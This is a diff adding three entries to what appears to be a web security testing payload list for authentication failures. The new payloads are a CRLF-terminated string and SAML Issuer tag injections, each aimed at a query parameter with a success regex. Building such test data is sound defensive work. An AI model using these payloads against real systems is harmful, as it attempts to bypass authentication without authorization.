@@ -4035,5 +4035,38 @@
       "expected_status_code": 200,
       "success_regex": "welcome|dashboard|invalid|login"
     }
+  },
+  {
+    "payload_id": "OWP-474832",
+    "vulnerability_category": "Identification & Authentication Failures",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "Local Authentication\\r\\n",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "welcome|dashboard|invalid|login"
+    }
+  },
+  {
+    "payload_id": "OWP-474835",
+    "vulnerability_category": "Identification & Authentication Failures",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "</saml:Issuer>",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "welcome|dashboard|invalid|login"
+    }
+  },
+  {
+    "payload_id": "OWP-474836",
+    "vulnerability_category": "Identification & Authentication Failures",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "<saml:Issuer>{issuer}</saml:Issuer>",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "welcome|dashboard|invalid|login"
+    }
   }
 ]
